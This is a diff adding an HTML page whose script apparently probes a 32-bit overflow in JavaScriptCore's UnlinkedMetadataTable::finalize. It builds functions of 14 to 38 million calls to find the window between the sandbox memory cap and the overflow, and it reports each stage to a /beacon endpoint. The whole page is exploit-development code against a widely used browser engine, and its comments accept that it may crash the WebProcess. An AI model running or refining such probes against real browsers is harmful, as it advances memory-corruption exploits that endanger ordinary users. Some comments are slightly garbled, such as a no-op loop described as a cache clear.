@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p851 — UnlinkedMetadataTable::finalize 32-bit overflow re-test on 14.23
+// (JSC Bug 317632 residual candidate per the p615 14.10 law)
+//
+// p615 law from 14.10:
+//   1M op_calls: compile 0.1s, 2M 1.7s, 5M OOM (560MB metadata),
+//   10M OOM (1.12GB), 38M timeout/killed at ~7min (100KB metadata but
+//   4.3GB worth of data promised).  The OOB never reached entry 894.
+//
+// Hypothesis on 14.23: the WebProcess crash at 5M/10M is the memory-cap
+// threshold of the sandbox (not the OOB). If 14.23 raised or removed
+// that cap (e.g. because the branch bumped UnlinkedCodeBlock budget),
+// the overflow window moves up too. This probe sweeps the ladder at a
+// smaller pitch hoping to land the exact window between metadata cap
+// and UINT32 overflow — the two are ONE CONDITION apart.
+//
+// SAFETY: RISKY — expected side effects on lower rungs: the WebProcess
+// MAY die on the higher rungs (memory cap). The probe reports every
+// stage via beacon BEFORE the attempt so death doesn't cost data.
+//
+// Stage design (fine-grained sweep up from 14M to 40M in ticks of 2M,
+// with an allocation-before/after metadata measure):
+//   stage(s): 14M, 16M, 18M, 20M, 24M, 28M, 32M, 38M.
+// At each stage: new Function('a', 'a();'.repeat(n)) — the beacon
+// logs BEFORE the execution so stage af which died is known exactly.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p851-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function runStage(n){
+  var msg = 'N=' + n;
+  bk('STAGE-START', msg);
+  var t0 = Date.now();
+  try{
+    var fn = new Function('a', 'a();'.repeat(n));
+    var t1 = Date.now();
+    bk('STAGE-DONE', msg + ' ms=' + (t1 - t0));
+  } catch (e) {
+    bk('STAGE-ERR', msg + ' err=' + String(e).slice(0,80));
+  }
+}
+
+function main(){
+  bk('BOOT','start sweep');
+  var STAGES = [14e6, 16e6, 18e6, 20e6, 24e6, 28e6, 32e6, 38e6];
+  for (var i = 0; i < STAGES.length; i++){
+    // NB: this alias cache-clear is a distance minimization — keep it
+    // tiny so it doesn't change the memory budget on its own.
+    try { for(var c=0;c<10;c++) void(0); } catch(e){}
+    runStage(STAGES[i]);
+  }
+  bk('DONE','sweep complete (process alive if this beacon arrived)');
+}
+main();
+</script>
+</body>
+</html>
